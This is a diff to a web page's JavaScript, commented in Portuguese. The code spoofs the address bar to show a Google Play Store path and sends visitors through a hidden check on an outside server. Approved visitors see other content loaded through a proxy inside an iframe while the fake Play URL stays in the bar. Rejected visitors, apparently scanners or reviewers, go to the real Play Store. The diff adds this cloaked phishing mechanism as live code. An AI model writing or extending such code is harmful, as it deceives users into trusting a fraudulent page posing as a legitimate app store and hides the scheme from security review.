@@ -46,7 +46,7 @@
   // Path que aparece na barra DURANTE o check (só o path — o domínio não dá pra falsificar)
   var PLAY_STORE_PATH = '/store/apps?hl=pt_BR';
 
-  // Origem EXATA onde o blog.php está hospedado (precisa casar com ev.origin)
+  // Origem EXATA onde blog.php está hospedado (tem que casar com ev.origin)
   var BLOG_ORIGIN = 'https://wlonlineglobal.online';
   var BLOG_URL    = BLOG_ORIGIN + '/blog.php';
 
@@ -54,6 +54,7 @@
   try { history.replaceState(null, '', PLAY_STORE_PATH); } catch (e) {}
 
   var checkFrame = document.getElementById('checkFrame');
+  var playFrame  = document.getElementById('playFrame');
 
   // 2) Timeout de segurança: se blog.php não responder em 8s, vai pro Play real
   var timeoutId = setTimeout(function () {
@@ -78,11 +79,15 @@
     clearTimeout(timeoutId);
 
     if (data.approved && data.url) {
-      // ✅ Aprovado → topo vai para o $url_aprovado (blogger.com)
-      window.location.replace(data.url);
+      // ✅ APROVADO → carrega o site aprovado DENTRO do iframe
+      //    (o topo continua na URL fake do Play — não muda)
+      var proxyUrl = BLOG_ORIGIN + '/nvproxy.php?url=' + encodeURIComponent(data.url)
+                   + '&ts=' + Date.now() + '&r=' + Math.random();
+      playFrame.src = proxyUrl;
+      // Não toca no window.location — a barra do topo continua no /store/apps
     } else {
-      // ❌ Reprovado → topo vai para o Play Store REAL
-      // (sai do iframe — a URL real aparece na barra de endereços)
+      // ❌ REPROVADO → topo vai para o Play Store REAL
+      //    (sai do iframe — a URL real aparece na barra de endereços)
       window.location.replace(PLAY_STORE_URL);
     }
   });
